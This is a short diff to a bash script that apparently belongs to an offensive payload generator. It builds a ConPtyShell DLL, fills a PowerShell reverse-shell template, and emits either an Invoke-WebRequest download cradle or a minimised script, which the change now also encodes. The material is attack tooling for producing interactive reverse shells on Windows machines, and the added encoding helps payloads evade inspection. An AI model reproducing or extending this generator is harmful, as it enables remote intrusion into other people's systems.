@@ -239,6 +239,10 @@ build_conpty_dll() {
 
 }
 
+create_powershell_interactive_shell_memory() {
+    get_powershell_interactive_shell_memory
+}
+
 get_powershell_interactive_shell_memory() {
 
     build_conpty_dll
@@ -250,12 +254,14 @@ get_powershell_interactive_shell_memory() {
     sed -i -E "s/\{payload_class\}/ConPtyShellMainClass/g" $target_psfile
     sed -i -E "s/\{payload_method\}/ConPtyShellMain/g" $target_psfile
     if [[ $reverse_shell_option == *"cradle"* ]]; then
-       cmd=$(generate_iwr_cradle "$target_psfile")
+       output_cmd=$(generate_iwr_cradle "$target_psfile")
     else
-        cmd=$(cat $target_psfile)
-        cmd=$(minimize_script "$cmd")
+        output_cmd=$(cat $target_psfile)
+        output_cmd=$(minimize_script "$output_cmd")
+        output_cmd=$(encode_powershell "$output_cmd")
     fi
-    echo "$cmd"
+    echo "$output_cmd"
+    cmd="$output_cmd"
     
 }
 
